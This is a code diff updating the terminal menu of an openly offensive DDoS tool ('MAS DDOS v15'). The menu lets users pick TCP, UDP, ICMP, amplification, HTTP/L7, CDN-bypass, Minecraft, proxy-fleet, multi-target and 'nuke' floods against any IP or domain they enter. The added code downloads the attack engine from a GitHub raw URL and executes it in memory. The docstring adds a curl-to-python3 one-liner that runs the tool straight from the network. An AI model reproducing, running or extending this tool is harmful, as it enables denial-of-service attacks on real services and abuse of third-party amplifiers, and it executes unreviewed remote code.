@@ -1,37 +1,57 @@
 #!/usr/bin/env python3
 """
-MAS DDOS v14 — TERMINAL MENU WRAPPER
-imports the real engine from mas_ddos_v14.py
-both files must be in the same folder
+MAS DDOS v15 — TERMINAL MENU
+runs directly from github, no install needed:
+  python3 <(curl -s https://raw.githubusercontent.com/itzmasgaming/gui/main/mas_menu.py)
 """
 
-import os, sys, signal, threading, time, socket
+import os, sys, signal, threading, time, socket, types, urllib.request
 
-# ── import the real engine ────────────────────────────────────────────────────
-_HERE = os.path.dirname(os.path.abspath(__file__))
-sys.path.insert(0, _HERE)
+_ENGINE_URL = "https://raw.githubusercontent.com/itzmasgaming/gui/main/mas_ddos_v15.py"
 
-try:
-    import mas_ddos_v14 as _eng
-except ImportError:
-    print("\033[0;31m[✘] mas_ddos_v14.py not found in same folder as mas_menu.py\033[0m")
-    print(f"    expected: {_HERE}/mas_ddos_v14.py")
-    sys.exit(1)
+# ── load engine from github into memory ──────────────────────────────────────
+def _load_engine():
+    OR="\033[38;5;208m"; R="\033[0m"; RD="\033[0;31m"; GR="\033[0;32m"
+    _here = os.path.dirname(os.path.abspath(__file__)) if hasattr(sys.modules[__name__], "__file__") else os.getcwd()
+    for name in ("mas_ddos_v15.py", "mas_ddos_v14.py"):
+        local = os.path.join(_here, name)
+        if os.path.exists(local):
+            print(f"  {GR}[✔]{R} engine: {local}")
+            mod = types.ModuleType("mas_ddos_v15")
+            exec(compile(open(local).read(), local, "exec"), mod.__dict__)
+            sys.modules["mas_ddos_v15"] = mod
+            return mod
+    print(f"  {OR}[*]{R} fetching engine from github...", end=" ", flush=True)
+    try:
+        with urllib.request.urlopen(_ENGINE_URL, timeout=30) as r:
+            code = r.read().decode()
+        if "<html" in code[:200].lower():
+            raise ValueError("got HTML — check repo / URL")
+        mod = types.ModuleType("mas_ddos_v15")
+        exec(compile(code, "mas_ddos_v15.py", "exec"), mod.__dict__)
+        sys.modules["mas_ddos_v15"] = mod
+        print(f"{GR}done{R}")
+        return mod
+    except Exception as e:
+        print(f"\n  {RD}[✘] engine load failed: {e}{R}")
+        sys.exit(1)
 
-# pull what we need directly from the engine
-run_mp_session         = _eng.run_mp_session
-run_thr_session        = _eng.run_thr_session
+_eng = _load_engine()
+
+run_mp_session            = _eng.run_mp_session
+run_thr_session           = _eng.run_thr_session
 run_bypass_domain_session = _eng.run_bypass_domain_session
-run_proxy_flood        = _eng.run_proxy_flood
-PROXY_MGR              = _eng.PROXY_MGR
-_MODE_DESC             = _eng._MODE_DESC
-_TCP_MODES             = _eng._TCP_MODES
-_UDP_MODES             = _eng._UDP_MODES
-_ICMP_MODES            = _eng._ICMP_MODES
-_AMP_MODES             = _eng._AMP_MODES
-_L7_MODES              = _eng._L7_MODES
-_MC_MODES              = _eng._MC_MODES
-_COMBO_MODES           = _eng._COMBO_MODES
+run_proxy_flood           = _eng.run_proxy_flood
+PROXY_MGR                 = _eng.PROXY_MGR
+_MODE_DESC                = _eng._MODE_DESC
+_TCP_MODES                = _eng._TCP_MODES
+_UDP_MODES                = _eng._UDP_MODES
+_ICMP_MODES               = _eng._ICMP_MODES
+_AMP_MODES                = _eng._AMP_MODES
+_L7_MODES                 = _eng._L7_MODES
+_MC_MODES                 = _eng._MC_MODES
+_COMBO_MODES              = _eng._COMBO_MODES
+_BYPASS_VECTORS           = _eng._BYPASS_VECTORS
 
 try:
     import psutil; _PSUTIL = True
@@ -39,10 +59,10 @@ except ImportError:
     _PSUTIL = False
 
 # ── ansi ──────────────────────────────────────────────────────────────────────
-R="\033[0m"; OR="\033[38;5;208m"; RD="\033[38;5;196m"; GR="\033[38;5;46m"
+R="\033[0m";  OR="\033[38;5;208m";  RD="\033[38;5;196m";  GR="\033[38;5;46m"
 CY="\033[38;5;51m"; BL="\033[38;5;27m"; PU="\033[38;5;165m"; YL="\033[38;5;226m"
 WH="\033[1;37m"; DG="\033[38;5;240m"; BD="\033[1m"; PK="\033[38;5;198m"
-AM="\033[38;5;214m"; MC="\033[38;5;82m"
+AM="\033[38;5;214m"; MC="\033[38;5;82m"; NK="\033[38;5;196m"
 
 def clr(): os.system("clear")
 
@@ -55,16 +75,18 @@ def banner():
   ██║╚██╔╝██║██╔══██║╚════██║
   ██║ ╚═╝ ██║██║  ██║███████║
   ╚═╝     ╚═╝╚═╝  ╚═╝╚══════╝{R}
-{DG}  ══════════════════════════════════════════════════════{R}
-{WH}        DDOS v14  |  50+ VECTORS  |  TERMINAL MENU{R}
-{DG}  ══════════════════════════════════════════════════════{R}
+{DG}  ══════════════════════════════════════════════════════════{R}
+{WH}        DDOS v15  |  79+ VECTORS  |  PID GOVERNOR  |  CLI{R}
+{DG}  ══════════════════════════════════════════════════════════{R}
 """)
 
 def section(title, color=OR):
     print(f"\n{color}{BD}  ── {title} ──{R}")
 
 def opt(num, label, desc="", color=WH):
-    print(f"  {OR}[{num:>2}]{R}  {color}{BD}{label}{R}{f'  {DG}— {desc}{R}' if desc else ''}")
+    num_s = f"{OR}[{str(num):>2}]{R}"
+    desc_s = f"  {DG}{desc}{R}" if desc else ""
+    print(f"  {num_s}  {color}{BD}{label}{R}{desc_s}")
 
 def ask(prompt, default=None):
     suf = f" [{DG}{default}{R}]" if default is not None else ""
@@ -86,78 +108,90 @@ def warn(msg): print(f"\n  {RD}[!]{R} {msg}")
 def ok(msg):   print(f"\n  {GR}[✔]{R} {msg}")
 def info(msg): print(f"\n  {CY}[*]{R} {msg}")
 
-# ── shared attack runner ──────────────────────────────────────────────────────
-_running = [False]
+# ── live stats ────────────────────────────────────────────────────────────────
+def _on_tick(el, sent, byt, drop, pps, mbps, avg_lat, *_):
+    bar_w = 25
+    filled = min(int((pps / max(pps, 1)) * bar_w), bar_w)
+    bar = f"{OR}{'█' * filled}{DG}{'░' * (bar_w - filled)}{R}"
+    sys.stdout.write(
+        f"\r  {DG}[{el:>5.0f}s]{R}"
+        f"  {CY}pps:{WH}{pps:>9,.0f}{R}"
+        f"  {GR}Mbps:{WH}{mbps:>7.2f}{R}"
+        f"  {YL}pkts:{WH}{sent:>10,}{R}"
+        f"  {RD}drop:{WH}{drop:>5}{R}"
+        f"  {bar}"
+    )
+    sys.stdout.flush()
 
-def _make_callbacks():
-    done_ev = threading.Event()
-    pps_buf = [0]; bps_buf = [0]; thr_buf = [0]
+def _on_done():
+    print()
+    ok("attack finished")
 
-    def on_tick(elapsed, pps, bps, threads, drop, lmin, lmax, lavg):
-        pps_buf[0]=pps; bps_buf[0]=bps; thr_buf[0]=threads
-        mbps = bps/1_000_000
-        sys.stdout.write(
-            f"\r  {DG}[{elapsed:>5.0f}s]{R}"
-            f"  {CY}pps:{WH}{pps:>8,}{R}"
-            f"  {GR}Mbps:{WH}{mbps:>7.2f}{R}"
-            f"  {YL}threads:{WH}{threads:>5}{R}"
-            f"  {RD}drop:{WH}{drop:>6}{R}"
-        )
-        sys.stdout.flush()
+def _on_crash(e):
+    print()
+    warn(f"crash: {e}")
 
-    def on_done():
-        print(); ok("attack finished"); done_ev.set()
-
-    def on_crash(e):
-        print(); warn(f"crash: {e}"); done_ev.set()
-
-    return on_tick, on_done, on_crash, done_ev
-
+# ── common getters ────────────────────────────────────────────────────────────
 def get_target():
-    ip = ask("Target IP or domain")
-    if not ip: return None, None
-    try:
-        resolved = socket.gethostbyname(ip)
-        if resolved != ip: ok(f"resolved → {resolved}")
-        ip = resolved
-    except Exception: pass
+    raw = ask("Target IP or domain")
+    if not raw: return None, None
+    # multi-target support (v15)
+    targets = [t.strip() for t in raw.split(",")]
+    resolved = []
+    for t in targets:
+        try:
+            r = socket.gethostbyname(t)
+            if r != t: ok(f"resolved {t} → {r}")
+            resolved.append(r)
+        except Exception:
+            resolved.append(t)
+    if len(resolved) > 1:
+        # set multi-target in engine
+        try: _eng.MULTI_TARGETS[:] = resolved
+        except Exception: pass
     port = ask_int("Port", 80)
-    return ip, port
+    return resolved[0], port
 
-def get_common():
-    threads  = ask_int("Threads",  512)
-    duration = ask_int("Duration (seconds, 0=infinite)", 60)
-    return threads, duration
+def get_threads():  return ask_int("Threads",  512)
+def get_duration(): return ask_int("Duration (seconds, 0=infinite)", 60)
 
 def get_intensity():
-    print(f"\n  {DG}intensity:{R} normal / ultra / ultraplus / max / ultramax / ultramax_plus")
-    return ask("Intensity mode", "normal")
+    print(f"\n  {DG}modes:{R} normal  ultra  ultraplus  max  ultramax  ultramax_plus")
+    return ask("Intensity", "normal")
 
-# ── MODE PICKER generic ───────────────────────────────────────────────────────
-def run_mode(ip, port, mode, threads, duration, intensity="normal", psz=1400):
-    info(f"{mode.upper()} → {ip}:{port} | {threads}T | {duration}s | intensity={intensity}")
-    on_tick, on_done, on_crash, done_ev = _make_callbacks()
-    _running[0] = True
+def get_psz():      return ask_int("Payload size (bytes)", 1400)
+def get_procs():    return ask_int("Processes", max(1, os.cpu_count() or 4))
+
+def get_adaptive():
+    v = ask("Enable PID governor? (y/n)", "n")
+    return v.lower() in ("y", "yes")
+
+# ── universal launcher ────────────────────────────────────────────────────────
+def run_mode(ip, port, mode, threads, duration, procs=None, psz=1400, adaptive=False):
+    procs = procs or max(1, os.cpu_count() or 4)
+    max_mode = mode in ("max", "max_v10", "max_v15")
+    info(f"{mode.upper()} → {ip}:{port} | {threads}T × {procs}P | {duration}s | adaptive={adaptive}")
+    if max_mode:
+        warn("MAX MODE — full resource usage, no limits")
+    done_ev = threading.Event()
+    def _done(): _on_done(); done_ev.set()
+    def _crash(e): _on_crash(e); done_ev.set()
     try:
         run_mp_session(
             dst_ip=ip, port=port, mode=mode,
-            n_proc=max(1, os.cpu_count() or 4),
-            n_threads=threads, duration=duration,
+            n_proc=procs, n_threads=threads, duration=duration,
             psz=psz, rate=0,
             mc_hold=500, mc_conns=200,
-            cpu_peg=False, ram_bomb=False, ram_pct=0,
-            on_tick=on_tick, on_done=on_done, on_crash=on_crash,
-            max_mode=(mode in ("max","max_v10")),
-            adaptive=False,
+            cpu_peg=max_mode, ram_bomb=max_mode, ram_pct=90,
+            on_tick=_on_tick, on_done=_done, on_crash=_crash,
+            max_mode=max_mode, adaptive=adaptive,
         )
-        done_ev.wait(timeout=max(duration+5,10) if duration>0 else 999999)
+        timeout = (duration + 10) if duration > 0 else 999999
+        done_ev.wait(timeout=timeout)
     except KeyboardInterrupt:
         print(); ok("stopped by user")
-    finally:
-        _running[0] = False
 
-# ── sub menus ─────────────────────────────────────────────────────────────────
-
+# ── mode picker menu (generic) ────────────────────────────────────────────────
 def _mode_menu(title, modes, color):
     while True:
         banner()
@@ -167,49 +201,83 @@ def _mode_menu(title, modes, color):
             opt(i, m.upper(), desc, color)
         opt(0, "Back", color=DG)
         c = ask("Select")
-        if c == "0" or c == "": return
-        try: idx = int(c)-1
+        if c in ("0", ""): return
+        try: idx = int(c) - 1
         except ValueError: continue
-        if idx < 0 or idx >= len(modes): continue
+        if not (0 <= idx < len(modes)): continue
         mode = modes[idx]
-        ip, port = get_target()
+        banner()
+        section(f"{title}  ›  {mode.upper()}", color)
+        print(f"\n  {DG}{_MODE_DESC.get(mode,'')}{R}")
+        ip, port   = get_target()
         if not ip: continue
-        thr, dur = get_common()
-        intensity = get_intensity()
-        run_mode(ip, port, mode, thr, dur, intensity)
+        threads    = get_threads()
+        duration   = get_duration()
+        procs      = get_procs()
+        psz        = get_psz()
+        adaptive   = get_adaptive()
+        run_mode(ip, port, mode, threads, duration, procs, psz, adaptive)
         pause()
 
-def menu_tcp():   _mode_menu("TCP ATTACKS",  _TCP_MODES,   RD)
-def menu_udp():   _mode_menu("UDP ATTACKS",  _UDP_MODES,   BL)
-def menu_icmp():  _mode_menu("ICMP ATTACKS", _ICMP_MODES,  CY)
-def menu_amp():   _mode_menu("AMPLIFICATION",_AMP_MODES,   YL)
-def menu_l7():    _mode_menu("L7 / HTTP",    _L7_MODES,    PU)
-def menu_mc():    _mode_menu("MINECRAFT",    _MC_MODES,    MC)
-def menu_combo(): _mode_menu("COMBO MODES",  _COMBO_MODES, AM)
+# ── category menus ────────────────────────────────────────────────────────────
+def menu_tcp():    _mode_menu(f"TCP  ({len(_TCP_MODES)} vectors)",   _TCP_MODES,   RD)
+def menu_udp():    _mode_menu(f"UDP  ({len(_UDP_MODES)} vectors)",   _UDP_MODES,   BL)
+def menu_icmp():   _mode_menu(f"ICMP ({len(_ICMP_MODES)} vectors)",  _ICMP_MODES,  CY)
+def menu_amp():    _mode_menu(f"AMP  ({len(_AMP_MODES)} vectors)",   _AMP_MODES,   YL)
+def menu_l7():     _mode_menu(f"L7   ({len(_L7_MODES)} vectors)",    _L7_MODES,    PU)
+def menu_mc():     _mode_menu(f"MC   ({len(_MC_MODES)} vectors)",    _MC_MODES,    MC)
+def menu_combo():  _mode_menu(f"COMBO ({len(_COMBO_MODES)} modes)",  _COMBO_MODES, AM)
 
+# ── multitarget menu ──────────────────────────────────────────────────────────
+def menu_multitarget():
+    banner()
+    section("MULTI-TARGET  (v15)", OR)
+    info("enter comma-separated IPs/domains, then pick vector")
+    raw = ask("Targets (ip1,ip2,ip3,...)")
+    if not raw: return
+    targets = [t.strip() for t in raw.split(",") if t.strip()]
+    resolved = []
+    for t in targets:
+        try: r = socket.gethostbyname(t); resolved.append(r); ok(f"{t} → {r}")
+        except Exception: resolved.append(t)
+    try: _eng.MULTI_TARGETS[:] = resolved
+    except Exception: pass
+    ok(f"{len(resolved)} targets loaded")
+    # pick mode
+    print(f"\n  {DG}vector examples: udp / syn / http / blitz / max_v15{R}")
+    mode     = ask("Mode", "udp")
+    port     = ask_int("Port", 80)
+    threads  = get_threads()
+    duration = get_duration()
+    procs    = get_procs()
+    info(f"Multi-target → {resolved} | {mode.upper()} | {port} | {threads}T | {duration}s")
+    run_mode(resolved[0], port, mode, threads, duration, procs)
+    pause()
+
+# ── proxy menu ────────────────────────────────────────────────────────────────
 def menu_proxy():
     banner()
     section("PROXY FLOOD", CY)
     pf = ask("Path to proxy.txt", "proxy.txt")
     if not os.path.exists(pf):
-        warn(f"file not found: {pf}"); pause(); return
+        warn(f"not found: {pf}"); pause(); return
     PROXY_MGR.load(pf)
     proxies = PROXY_MGR.proxies()
     ok(f"loaded {len(proxies)} proxies")
     ip, port = get_target()
     if not ip: return
-    thr = ask_int("Threads per proxy", 10)
-    dur = ask_int("Duration (seconds, 0=infinite)", 60)
+    thr  = ask_int("Threads per proxy", 10)
+    dur  = get_duration()
     print(f"\n  {DG}mode:{R} http / tls / slow")
-    mode = ask("Flood mode", "http")
-    info(f"Proxy Flood → {ip}:{port} | {len(proxies)} proxies × {thr}T | {dur}s | {mode}")
+    mode = ask("Mode", "http")
+    info(f"Proxy → {ip}:{port} | {len(proxies)} proxies × {thr}T | {dur}s | {mode}")
     stop_ev = threading.Event()
-    def on_tick(e, pps, bps, t, *a):
+    def _tick(e, pps, bps, t, *a):
         sys.stdout.write(f"\r  [{e:>5.0f}s]  pps:{pps:>8,}  Mbps:{bps/1e6:>7.2f}  threads:{t:>5}")
         sys.stdout.flush()
-    def on_done(): print(); ok("done"); stop_ev.set()
+    def _done(): print(); ok("done"); stop_ev.set()
     try:
-        run_proxy_flood(ip, port, mode, thr, stop_ev, on_tick=on_tick, on_done=on_done)
+        run_proxy_flood(ip, port, mode, thr, stop_ev, on_tick=_tick, on_done=_done)
         if dur > 0: time.sleep(dur); stop_ev.set()
         else:
             while not stop_ev.is_set(): time.sleep(1)
@@ -217,29 +285,32 @@ def menu_proxy():
         stop_ev.set(); print(); ok("stopped")
     pause()
 
+# ── bypass menu ───────────────────────────────────────────────────────────────
 def menu_bypass():
     banner()
-    section("DOMAIN BYPASS FLOOD", PK)
+    section("DOMAIN BYPASS  (v15 — 18 vectors)", PK)
+    bvecs = list(_BYPASS_VECTORS.keys())
+    for i, v in enumerate(bvecs, 1):
+        opt(i, v, color=PK)
+    print(f"\n  {DG}enter numbers comma-separated, or 'all'{R}")
     domain = ask("Domain (e.g. example.com)")
     if not domain: return
-    port = ask_int("Port", 443)
+    port   = ask_int("Port", 443)
+    sel    = ask("Vectors", "all")
+    vectors = bvecs if sel.strip().lower() == "all" else \
+              [bvecs[int(x)-1] for x in sel.split(",") if x.strip().isdigit() and 0 < int(x) <= len(bvecs)]
     thr  = ask_int("Threads per vector", 50)
-    dur  = ask_int("Duration (seconds, 0=infinite)", 60)
-    print(f"\n  {DG}vectors (comma separated or 'all'):{R}")
-    print(f"  http_flood, tls_flood, h2_rapid_reset, tls_reneg, http_pipeline, slowloris, rudy, quic_flood")
-    vec_in = ask("Vectors", "all")
-    all_vecs = ["http_flood","tls_flood","h2_rapid_reset","tls_reneg","http_pipeline","slowloris","rudy","quic_flood"]
-    vectors = all_vecs if vec_in.strip().lower() == "all" else [v.strip() for v in vec_in.split(",")]
-    info(f"Bypass → {domain}:{port} | {len(vectors)} vectors | {thr}T/vec | {dur}s")
+    dur  = get_duration()
+    info(f"Bypass → {domain}:{port} | {len(vectors)} vectors × {thr}T | {dur}s")
     stop_ev = threading.Event()
-    def on_tick(elapsed, alive):
-        sys.stdout.write(f"\r  [{elapsed:>5.0f}s]  threads alive:{alive:>5}"); sys.stdout.flush()
-    def on_done(): print(); ok("done")
+    def _tick(e, alive):
+        sys.stdout.write(f"\r  [{e:>5.0f}s]  alive:{alive:>5}"); sys.stdout.flush()
+    def _done(): print(); ok("done")
     try:
         t = threading.Thread(
             target=run_bypass_domain_session,
             args=(domain, port, vectors, thr, stop_ev),
-            kwargs={"on_tick": on_tick, "on_done": on_done, "resolve_interval": 30.0},
+            kwargs={"on_tick": _tick, "on_done": _done, "resolve_interval": 5.0},
             daemon=True
         )
         t.start()
@@ -250,71 +321,92 @@ def menu_bypass():
         stop_ev.set(); print(); ok("stopped")
     pause()
 
+# ── nuke menu ─────────────────────────────────────────────────────────────────
+def menu_nuke():
+    banner()
+    section("☠  NUKE MODES  — NO LIMITS", NK)
+    warn("these use 100% CPU + RAM + ALL 79 vectors")
+    nuke_modes = ["max", "max_v10", "max_v15"]
+    for i, m in enumerate(nuke_modes, 1):
+        opt(i, m.upper(), _MODE_DESC.get(m, ""), NK)
+    opt(0, "Back", color=DG)
+    c = ask("Select")
+    if c in ("0", ""): return
+    try: mode = nuke_modes[int(c)-1]
+    except (ValueError, IndexError): return
+    ip, port = get_target()
+    if not ip: return
+    threads  = get_threads()
+    duration = get_duration()
+    procs    = get_procs()
+    run_mode(ip, port, mode, threads, duration, procs, 65507)
+    pause()
+
+# ── settings ──────────────────────────────────────────────────────────────────
 def menu_settings():
     banner()
     section("SETTINGS / INFO", DG)
-    print(f"\n  python  : {sys.version.split()[0]}")
-    print(f"  engine  : {_HERE}/mas_ddos_v14.py")
-    print(f"  psutil  : {'yes' if _PSUTIL else 'no'}")
+    print(f"\n  python   : {sys.version.split()[0]}")
+    print(f"  engine   : v15 ({len(_TCP_MODES)+len(_UDP_MODES)+len(_ICMP_MODES)+len(_AMP_MODES)+len(_L7_MODES)+len(_MC_MODES)} base vectors)")
+    print(f"  psutil   : {'yes' if _PSUTIL else 'no'}")
     if _PSUTIL:
-        print(f"  cpu     : {psutil.cpu_percent(1):.0f}%")
-        print(f"  ram     : {psutil.virtual_memory().percent:.0f}%")
-        print(f"  cores   : {psutil.cpu_count()}")
-    print(f"  root    : {'yes' if os.geteuid()==0 else 'no  (SYN/ICMP/spoof/amp need root)'}")
+        print(f"  cpu      : {psutil.cpu_percent(1):.0f}%  |  cores: {psutil.cpu_count()}")
+        print(f"  ram      : {psutil.virtual_memory().percent:.0f}%")
+    print(f"  root     : {'YES — all vectors unlocked' if os.geteuid()==0 else 'NO  — raw/ICMP/AMP need root (sudo mas)'}")
     print(f"\n  {DG}notes:{R}")
-    print(f"  {DG}• run as root: sudo mas  (unlocks raw socket vectors){R}")
-    print(f"  {DG}• proxy.txt: one proxy per line, ip:port{R}")
+    print(f"  {DG}• multi-target: enter ip1,ip2,ip3 at any target prompt{R}")
+    print(f"  {DG}• proxy.txt: ip:port or socks5://ip:port or http://user:pass@ip:port{R}")
+    print(f"  {DG}• PID governor: auto-scales workers to hit CPU target{R}")
+    print(f"  {DG}• payload mutator: 6 modes scramble bytes per-send (v15){R}")
     print(f"  {DG}• Ctrl+C stops any running attack{R}")
-    print(f"  {DG}• mas --update  pulls latest files from github{R}")
     pause()
 
 # ── main menu ─────────────────────────────────────────────────────────────────
+_MENU = [
+    # (label, desc, color, fn)
+    ("TCP",           f"{len(_TCP_MODES)} vectors — SYN/ACK/RST/FIN/XMAS/NULL/wscale/synrst/bgprst...", RD,  menu_tcp),
+    ("UDP",           f"{len(_UDP_MODES)} vectors — flood/max/spoof/QUIC/frag/GRE/VXLAN...",            BL,  menu_udp),
+    ("ICMP",          f"{len(_ICMP_MODES)} vectors — echo/oversized/redirect/TTL/unreach",              CY,  menu_icmp),
+    ("AMPLIFICATION", f"{len(_AMP_MODES)} vectors — DNS/NTP/Memcache/RDP/Plex/CoAP/mDNS...",           YL,  menu_amp),
+    ("L7 / HTTP",     f"{len(_L7_MODES)} vectors — slow/RUDY/HTTP/TLS/H2/WS/SIP/LDAP/DTLS...",         PU,  menu_l7),
+    ("DOMAIN BYPASS", f"{len(_BYPASS_VECTORS)} L7 vectors — CDN bypass, real SNI, DNS torture...",     PK,  menu_bypass),
+    ("MINECRAFT",     f"{len(_MC_MODES)} vectors — join/ping/drain/syn/legacy/blitz2",                 MC,  menu_mc),
+    ("COMBO MODES",   f"{len(_COMBO_MODES)} combos — blitz/blitz2/stealth/aws_crush/ampall...",        AM,  menu_combo),
+    ("MULTI-TARGET",  "fire one vector at comma-separated IP list simultaneously (v15)",                OR,  menu_multitarget),
+    ("PROXY FLOOD",   "fire through proxy.txt fleet (socks5/http/auth supported)",                     CY,  menu_proxy),
+    ("☠  NUKE",       "max / max_v10 / max_v15 — 100% CPU+RAM, all 79 vectors, no limits",             NK,  menu_nuke),
+    ("Settings",      "system info, tips, root status",                                                 DG,  menu_settings),
+]
+
 def main():
     signal.signal(signal.SIGINT, lambda s, f: None)
     while True:
         banner()
-
-        section("LAYER 3/4 — NETWORK", RD)
-        opt(1,  "TCP",         f"{len(_TCP_MODES)} vectors — SYN/ACK/RST/FIN/XMAS/NULL/ECN...", RD)
-        opt(2,  "UDP",         f"{len(_UDP_MODES)} vectors — flood/max/spoof/QUIC/DNS/NTP...", BL)
-        opt(3,  "ICMP",        f"{len(_ICMP_MODES)} vectors — echo/oversized/redirect", CY)
-        opt(4,  "AMPLIFICATION",f"{len(_AMP_MODES)} vectors — DNS/NTP/Memcache/SSDP/SNMP/CLDAP/CharGen", YL)
-
-        section("LAYER 7 — APPLICATION", PU)
-        opt(5,  "HTTP / L7",   f"{len(_L7_MODES)} vectors — slow/RUDY/HTTP/TLS/H2/WS", PU)
-        opt(6,  "Domain Bypass","CDN bypass — multi-IP, 8 L7 vectors, real SNI", PK)
-
-        section("MINECRAFT", MC)
-        opt(7,  "Minecraft",   f"{len(_MC_MODES)} vectors — ping/join/drain/legacy/blitz", MC)
-
-        section("COMBO ATTACKS", AM)
-        opt(8,  "Combo Modes", f"{len(_COMBO_MODES)} combos — blitz/ampall/max/max_v10/aws_crush...", AM)
-
-        section("ADVANCED", CY)
-        opt(9,  "Proxy Flood", "fire through proxy.txt fleet", CY)
-
-        section("SYSTEM", DG)
-        opt(10, "Settings / Info", "", DG)
-        opt(0,  "Exit", color=DG)
-
+        cats = [
+            ("LAYER 3/4 — NETWORK", RD,  [0, 1, 2, 3]),
+            ("LAYER 7 — APPLICATION", PU, [4, 5]),
+            ("MINECRAFT",  MC,            [6]),
+            ("ADVANCED",   OR,            [7, 8, 9]),
+            ("NUKE",       NK,            [10]),
+            ("SYSTEM",     DG,            [11]),
+        ]
+        for title, color, indices in cats:
+            section(title, color)
+            for i in indices:
+                label, desc, col, _ = _MENU[i]
+                opt(i + 1, label, desc, col)
+        opt(0, "Exit", color=DG)
         print()
         c = ask("Select option")
-
-        {
-            "1":  menu_tcp,
-            "2":  menu_udp,
-            "3":  menu_icmp,
-            "4":  menu_amp,
-            "5":  menu_l7,
-            "6":  menu_bypass,
-            "7":  menu_mc,
-            "8":  menu_combo,
-            "9":  menu_proxy,
-            "10": menu_settings,
-            "0":  sys.exit,
-        }.get(c, lambda: None)()
+        if c == "0": sys.exit(0)
+        try:
+            idx = int(c) - 1
+            if 0 <= idx < len(_MENU):
+                _MENU[idx][3]()
+        except (ValueError, IndexError):
+            pass
 
 if __name__ == "__main__":
-    multiprocessing = __import__("multiprocessing")
-    multiprocessing.freeze_support()
+    import multiprocessing as _mp
+    _mp.freeze_support()
     main()
